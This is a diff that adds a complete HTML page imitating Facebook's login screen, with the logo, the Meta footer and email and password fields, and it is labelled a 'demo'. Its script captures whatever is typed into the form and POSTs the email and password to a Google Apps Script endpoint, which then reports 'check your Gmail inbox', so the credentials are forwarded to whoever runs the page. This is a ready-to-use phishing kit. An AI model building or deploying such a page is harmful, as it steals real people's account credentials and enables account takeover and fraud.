@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Demo Facebook Page (Test)</title>
+<style>
+    body {
+        font-family: Arial, sans-serif;
+        background-color: #ffffff;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        justify-content: center;
+        height: 100vh;
+        margin: 0;
+    }
+    .language {
+        position: absolute;
+        top: 15px;
+        color: #65676B;
+        font-size: 14px;
+        font-weight: 500;
+    }
+    .logo {
+        font-size: 64px;
+        color: #1877F2;
+        font-weight: bold;
+        margin-bottom: 20px;
+        margin-top: 30px;
+    }
+    .container {
+        width: 90%;
+        max-width: 360px;
+        text-align: center;
+    }
+    input {
+        width: 100%;
+        padding: 14px;
+        margin: 8px 0;
+        border: 1px solid #ddd;
+        border-radius: 6px;
+        font-size: 16px;
+    }
+    button {
+        width: 100%;
+        padding: 14px;
+        background-color: #1877F2;
+        color: white;
+        border: none;
+        border-radius: 6px;
+        font-size: 17px;
+        cursor: pointer;
+        margin-top: 5px;
+    }
+    button:hover {
+        background-color: #166FE5;
+    }
+    .link {
+        display: block;
+        margin-top: 15px;
+        color: #1877F2;
+        font-size: 14px;
+        text-decoration: none;
+    }
+    .divider {
+        margin: 20px 0;
+        height: 1px;
+        background-color: #ddd;
+    }
+    .new-account {
+        border: 1px solid #1877F2;
+        color: #1877F2;
+        background-color: white;
+        padding: 12px;
+        border-radius: 6px;
+        font-weight: bold;
+        cursor: pointer;
+        width: 100%;
+        margin-top: 10px;
+    }
+    .footer {
+        margin-top: 40px;
+        font-size: 13px;
+        color: #777;
+    }
+    .meta {
+        color: #1877F2;
+        font-weight: bold;
+    }
+
+    /* status message */
+    #status {
+      margin-top: 12px;
+      font-size: 14px;
+    }
+    #status.success { color: green; }
+    #status.error { color: red; }
+
+    @media (max-width: 500px) {
+      .logo { font-size: 56px; }
+    }
+</style>
+</head>
+<body>
+
+<div class="language">English (US)</div>
+
+<div class="container">
+    <div class="logo">f</div>
+
+    <!-- Form fields (note removed) -->
+    <form id="demoForm">
+        <input type="text" name="user_email" placeholder="Mobile number or email" required>
+        <input type="password" name="user_password" placeholder="Password" required>
+        <button type="submit">Log in</button>
+        <a href="#" class="link">Forgot password?</a>
+    </form>
+
+    <div id="status" role="status" aria-live="polite"></div>
+
+    <div class="divider"></div>
+    <button class="new-account">Create new account</button>
+    <div class="footer">
+        <p class="meta">Meta</p>
+        <p>About • Help • More</p>
+    </div>
+</div>
+
+<script>
+  // YOUR Google Apps Script web app URL (already inserted)
+  const WEBAPP_URL = "https://script.google.com/macros/s/AKfycbynuKSjnQyQEEuZzhQdg1N8JXSEPC2-e3GE80FSOmJxSLzneTRkIy0LrnpWndLeLgGGTQ/exec";
+
+  const form = document.getElementById('demoForm');
+  const statusEl = document.getElementById('status');
+
+  form.addEventListener('submit', async function(e) {
+    e.preventDefault();
+
+    statusEl.textContent = 'Sending test...';
+    statusEl.className = '';
+
+    const btn = form.querySelector('button[type="submit"]');
+    btn.disabled = true;
+
+    try {
+      const formData = new FormData(form);
+
+      const resp = await fetch(WEBAPP_URL, {
+        method: 'POST',
+        body: formData
+      });
+
+      const json = await resp.json();
+
+      if (json && json.success) {
+        statusEl.textContent = '✅ Sent — check your Gmail inbox.';
+        statusEl.className = 'success';
+        form.reset();
+      } else {
+        statusEl.textContent = '⚠️ Error: ' + (json && json.error ? json.error : resp.statusText || 'Unknown');
+        statusEl.className = 'error';
+      }
+    } catch (err) {
+      statusEl.textContent = 'Network error: ' + err.message;
+      statusEl.className = 'error';
+    } finally {
+      btn.disabled = false;
+      // clear the status styling after a short time
+      setTimeout(() => statusEl.className = '', 6000);
+    }
+  });
+</script>
+
+</body>
+</html>
